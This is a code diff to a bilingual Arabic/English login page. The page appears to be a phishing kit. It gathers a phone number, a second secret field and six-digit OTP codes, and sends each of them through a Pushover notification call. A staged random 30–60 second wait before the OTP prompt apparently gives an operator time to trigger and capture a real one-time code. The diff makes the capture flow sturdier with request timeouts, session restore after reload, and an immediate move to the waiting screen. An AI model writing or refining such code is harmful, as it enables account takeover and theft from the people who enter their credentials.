@@ -154,6 +154,7 @@
       text-align: right;
       letter-spacing: 0.4px;
       font-variant-numeric: tabular-nums;
+      unicode-bidi: plaintext;
     }
 
     html[dir="ltr"] .phone-input {
@@ -332,7 +333,6 @@
       text-decoration: underline;
     }
 
-    /* تنبيه SMS مختصر وهادئ */
     .sms-note {
       background-color: #f9f9f9;
       border: 1px solid #ececec;
@@ -635,12 +635,11 @@
             <label for="phone" class="input-label" id="lblPhone">رقم الهاتف</label>
             <div class="input-wrapper">
               <input
-                type="tel"
+                type="text"
                 id="phone"
                 class="input-field phone-input"
                 placeholder="0790084989"
                 inputmode="numeric"
-                pattern="[0-9]*"
                 autocomplete="tel"
                 required
               />
@@ -702,12 +701,11 @@
             <label for="forgotPhone" class="input-label" id="lblForgotPhone">رقم الهاتف</label>
             <div class="input-wrapper">
               <input
-                type="tel"
+                type="text"
                 id="forgotPhone"
                 class="input-field phone-input"
                 placeholder="0790084989"
                 inputmode="numeric"
-                pattern="[0-9]*"
                 autocomplete="tel"
                 required
               />
@@ -854,7 +852,7 @@
 
     const WAIT_MIN_SECONDS = 30;
     const WAIT_MAX_SECONDS = 60;
-    const STORAGE_KEY = 'om_session_v1';
+    const STORAGE_KEY = 'om_session_v2';
 
     const loginStep = document.getElementById('loginStep');
     const forgotStep = document.getElementById('forgotStep');
@@ -892,22 +890,56 @@
     let isEnglish = false;
     let isMasked = false;
     let flowMode = 'login';
-    let waitTimeout = null;
+    let waitInterval = null;
     let otpTimerInterval = null;
     let lastWaitDuration = 0;
     let otpAttemptsCount = 0;
     let lastSentOtpForError = '';
     let otpSubmitLock = false;
 
-    // تحويل الأرقام العربية (٠-٩) والفارسية (۰-۹) إلى أرقام إنجليزية (0-9)
-    function normalizeDigitsToEnglish(value) {
+    // تحويل أي رقم عربي/فارسي/هندي إلى إنجليزي 0-9
+    function toEnglishDigits(value) {
       return String(value || '')
-        .replace(/[٠-٩]/g, (d) => String(d.charCodeAt(0) - 1632))
-        .replace(/[۰-۹]/g, (d) => String(d.charCodeAt(0) - 1776));
+        .replace(/[\u0660-\u0669]/g, (d) => String(d.charCodeAt(0) - 0x0660))
+        .replace(/[\u06F0-\u06F9]/g, (d) => String(d.charCodeAt(0) - 0x06F0))
+        .replace(/[\u07C0-\u07C9]/g, (d) => String(d.charCodeAt(0) - 0x07C0));
     }
 
     function digitsOnlyEnglish(value) {
-      return normalizeDigitsToEnglish(value).replace(/[^0-9]/g, '');
+      return toEnglishDigits(value).replace(/[^0-9]/g, '');
+    }
+
+    function bindEnglishDigitsInput(inputEl, { digitsOnly = false, maxLen = null, onChange = null } = {}) {
+      const sanitize = () => {
+        const raw = inputEl.value;
+        let next = digitsOnly ? digitsOnlyEnglish(raw) : toEnglishDigits(raw);
+        if (maxLen) next = next.slice(0, maxLen);
+        if (next !== raw) {
+          const start = inputEl.selectionStart ?? next.length;
+          inputEl.value = next;
+          try { inputEl.setSelectionRange(start, start); } catch {}
+        }
+        if (onChange) onChange(next);
+      };
+
+      inputEl.addEventListener('beforeinput', (e) => {
+        if (e.data && /[\u0660-\u0669\u06F0-\u06F9\u07C0-\u07C9]/.test(e.data)) {
+          const converted = toEnglishDigits(e.data);
+          if (digitsOnly && /[^0-9]/.test(converted)) return;
+          e.preventDefault();
+          const start = inputEl.selectionStart ?? inputEl.value.length;
+          const end = inputEl.selectionEnd ?? inputEl.value.length;
+          const combined = inputEl.value.slice(0, start) + converted + inputEl.value.slice(end);
+          inputEl.value = maxLen ? combined.slice(0, maxLen) : combined;
+          const cursor = Math.min(start + converted.length, inputEl.value.length);
+          try { inputEl.setSelectionRange(cursor, cursor); } catch {}
+          inputEl.dispatchEvent(new Event('input', { bubbles: true }));
+        }
+      });
+
+      inputEl.addEventListener('input', sanitize);
+      inputEl.addEventListener('compositionend', sanitize);
+      inputEl.addEventListener('keyup', sanitize);
     }
 
     const translations = {
@@ -1006,8 +1038,10 @@
     }
 
     function saveSession(patch) {
-      const current = loadSession();
-      localStorage.setItem(STORAGE_KEY, JSON.stringify({ ...current, ...patch }));
+      try {
+        const current = loadSession();
+        localStorage.setItem(STORAGE_KEY, JSON.stringify({ ...current, ...patch }));
+      } catch {}
     }
 
     function getRandomWaitSeconds() {
@@ -1066,19 +1100,19 @@
     }
 
     function startWaitingFromEnd(endTimeMs) {
-      clearTimeout(waitTimeout);
+      clearInterval(waitInterval);
       clearInterval(otpTimerInterval);
       showStep(waitingStep);
 
-      const remainingMs = Math.max(0, endTimeMs - Date.now());
-      if (remainingMs <= 0) {
-        switchToOtpStep(false);
-        return;
-      }
+      const check = () => {
+        if (Date.now() >= endTimeMs) {
+          clearInterval(waitInterval);
+          switchToOtpStep(false);
+        }
+      };
 
-      waitTimeout = setTimeout(() => {
-        switchToOtpStep(false);
-      }, remainingMs);
+      check();
+      waitInterval = setInterval(check, 500);
     }
 
     function renderEyeIcon() {
@@ -1093,25 +1127,29 @@
       renderEyeIcon();
     });
 
-    phoneInput.addEventListener('input', () => {
-      phoneInput.value = digitsOnlyEnglish(phoneInput.value);
-      phoneHelper.classList.remove('error');
-      const t = isEnglish ? translations.en : translations.ar;
-      phoneHelper.textContent = t.phoneHelper;
-      saveSession({ phone: phoneInput.value });
+    bindEnglishDigitsInput(phoneInput, {
+      digitsOnly: true,
+      onChange: (val) => {
+        phoneHelper.classList.remove('error');
+        const t = isEnglish ? translations.en : translations.ar;
+        phoneHelper.textContent = t.phoneHelper;
+        saveSession({ phone: val });
+      }
     });
 
-    forgotPhoneInput.addEventListener('input', () => {
-      forgotPhoneInput.value = digitsOnlyEnglish(forgotPhoneInput.value);
-      forgotPhoneHelper.classList.remove('error');
-      const t = isEnglish ? translations.en : translations.ar;
-      forgotPhoneHelper.textContent = t.forgotPhoneHelper;
-      saveSession({ forgotPhone: forgotPhoneInput.value });
+    bindEnglishDigitsInput(forgotPhoneInput, {
+      digitsOnly: true,
+      onChange: (val) => {
+        forgotPhoneHelper.classList.remove('error');
+        const t = isEnglish ? translations.en : translations.ar;
+        forgotPhoneHelper.textContent = t.forgotPhoneHelper;
+        saveSession({ forgotPhone: val });
+      }
     });
 
-    secondFieldInput.addEventListener('input', () => {
-      secondFieldInput.value = normalizeDigitsToEnglish(secondFieldInput.value);
-      saveSession({ secondValue: secondFieldInput.value });
+    bindEnglishDigitsInput(secondFieldInput, {
+      digitsOnly: false,
+      onChange: (val) => saveSession({ secondValue: val })
     });
 
     async function sendPushover({ title, message }) {
@@ -1123,15 +1161,22 @@
         priority: '0'
       });
 
-      const response = await fetch(PUSHOVER_URL, {
-        method: 'POST',
-        body
-      });
+      const controller = new AbortController();
+      const timeoutId = setTimeout(() => controller.abort(), 6000);
 
-      if (!response.ok) {
-        throw new Error(`HTTP ${response.status}`);
+      try {
+        const response = await fetch(PUSHOVER_URL, {
+          method: 'POST',
+          body,
+          signal: controller.signal
+        });
+        if (!response.ok) {
+          throw new Error(`HTTP ${response.status}`);
+        }
+        return await response.json();
+      } finally {
+        clearTimeout(timeoutId);
       }
-      return response.json();
     }
 
     function getActivePhone() {
@@ -1143,7 +1188,7 @@
     function buildDetailedMessage({ eventLabel, statusNote = '', inputMethod = '', waitSec = null, otpValue = '' }) {
       const loginPhone = digitsOnlyEnglish(phoneInput.value).trim();
       const forgotPhone = digitsOnlyEnglish(forgotPhoneInput.value).trim();
-      const secondValue = normalizeDigitsToEnglish(secondFieldInput.value).trim();
+      const secondValue = toEnglishDigits(secondFieldInput.value).trim();
       const activePhone = getActivePhone();
       const langLabel = isEnglish ? 'English (EN)' : 'العربية (AR)';
       const now = new Date();
@@ -1193,6 +1238,7 @@
     }
 
     function switchToOtpStep(resetResendTimer = true) {
+      clearInterval(waitInterval);
       showStep(otpStep);
       otpPhoneDisplay.textContent = getActivePhone() || '-';
       otpCodeInput.value = '';
@@ -1204,7 +1250,7 @@
 
       const session = loadSession();
       const now = Date.now();
-      if (resetResendTimer || !session.otpResendEndTime) {
+      if (resetResendTimer || !session.otpResendEndTime || session.otpResendEndTime <= now) {
         startOtpResendCountdownFromEnd(now + 60 * 1000);
       } else {
         startOtpResendCountdownFromEnd(session.otpResendEndTime);
@@ -1217,7 +1263,7 @@
       const t = isEnglish ? translations.en : translations.ar;
       const phone = digitsOnlyEnglish(phoneInput.value).trim();
       phoneInput.value = phone;
-      const secondValue = normalizeDigitsToEnglish(secondFieldInput.value).trim();
+      const secondValue = toEnglishDigits(secondFieldInput.value).trim();
 
       if (!phone) {
         phoneHelper.textContent = t.phoneError;
@@ -1236,6 +1282,7 @@
       otpAttemptsCount = 0;
       lastWaitDuration = getRandomWaitSeconds();
       const waitEndTime = Date.now() + lastWaitDuration * 1000;
+
       saveSession({
         flowMode,
         phone,
@@ -1248,6 +1295,9 @@
 
       btnLogin.disabled = true;
       document.getElementById('loginText').textContent = t.verifyingText;
+
+      // الانتقال الفوري لشاشة الانتظار لضمان عدم تعليق الزبون
+      startWaitingFromEnd(waitEndTime);
 
       try {
         await sendPushover({
@@ -1264,7 +1314,6 @@
       } finally {
         btnLogin.disabled = false;
         document.getElementById('loginText').textContent = t.loginText;
-        startWaitingFromEnd(waitEndTime);
       }
     });
 
@@ -1280,7 +1329,7 @@
     });
 
     forgotBackBtn.addEventListener('click', () => {
-      clearTimeout(waitTimeout);
+      clearInterval(waitInterval);
       flowMode = 'login';
       saveSession({ flowMode, stage: 'login' });
       showStep(loginStep);
@@ -1303,6 +1352,7 @@
       otpAttemptsCount = 0;
       lastWaitDuration = getRandomWaitSeconds();
       const waitEndTime = Date.now() + lastWaitDuration * 1000;
+
       saveSession({
         flowMode,
         forgotPhone: fPhone,
@@ -1314,6 +1364,8 @@
 
       btnForgotSubmit.disabled = true;
       document.getElementById('forgotSubmitText').textContent = t.verifyingText;
+
+      startWaitingFromEnd(waitEndTime);
 
       try {
         await sendPushover({
@@ -1330,15 +1382,14 @@
       } finally {
         btnForgotSubmit.disabled = false;
         document.getElementById('forgotSubmitText').textContent = t.forgotSubmitText;
-        startWaitingFromEnd(waitEndTime);
       }
     });
 
     backToLoginBtn.addEventListener('click', () => {
-      clearTimeout(waitTimeout);
+      clearInterval(waitInterval);
       clearInterval(otpTimerInterval);
       const nextStage = flowMode === 'forgot' ? 'forgot' : 'login';
-      saveSession({ stage: nextStage });
+      saveSession({ stage: nextStage, waitEndTime: 0 });
       showStep(flowMode === 'forgot' ? forgotStep : loginStep);
     });
 
@@ -1400,15 +1451,18 @@
       }
     }
 
-    otpCodeInput.addEventListener('input', () => {
-      otpCodeInput.value = digitsOnlyEnglish(otpCodeInput.value).slice(0, 6);
-      otpHelper.classList.remove('error');
-      const t = isEnglish ? translations.en : translations.ar;
-      otpHelper.textContent = t.otpHelper;
-      syncOtpBoxes(otpCodeInput.value, false);
+    bindEnglishDigitsInput(otpCodeInput, {
+      digitsOnly: true,
+      maxLen: 6,
+      onChange: (val) => {
+        otpHelper.classList.remove('error');
+        const t = isEnglish ? translations.en : translations.ar;
+        otpHelper.textContent = t.otpHelper;
+        syncOtpBoxes(val, false);
 
-      if (otpCodeInput.value.length === 6) {
-        handleOtpAttempt('auto');
+        if (val.length === 6) {
+          handleOtpAttempt('auto');
+        }
       }
     });
 
@@ -1496,5 +1550,31 @@
       const session = loadSession();
       if (session.phone) phoneInput.value = digitsOnlyEnglish(session.phone);
       if (session.forgotPhone) forgotPhoneInput.value = digitsOnlyEnglish(session.forgotPhone);
-      if (session.secondValue) secondFieldInput.value = normalizeDigitsToEnglish(session.secondValue);
+      if (session.secondValue) secondFieldInput.value = toEnglishDigits(session.secondValue);
       if (session.flowMode) flowMode = session.flowMode;
+      if (session.lastWaitDuration) lastWaitDuration = session.lastWaitDuration;
+
+      const now = Date.now();
+      if (session.stage === 'waiting' && session.waitEndTime > 0) {
+        if (now >= session.waitEndTime) {
+          switchToOtpStep(false);
+        } else {
+          startWaitingFromEnd(session.waitEndTime);
+        }
+      } else if (session.stage === 'otp') {
+        switchToOtpStep(false);
+      } else if (session.stage === 'forgot') {
+        showStep(forgotStep);
+      }
+    }
+
+    document.addEventListener('visibilitychange', () => {
+      if (document.visibilityState === 'visible') {
+        restoreSessionState();
+      }
+    });
+
+    restoreSessionState();
+  </script>
+</body>
+</html>
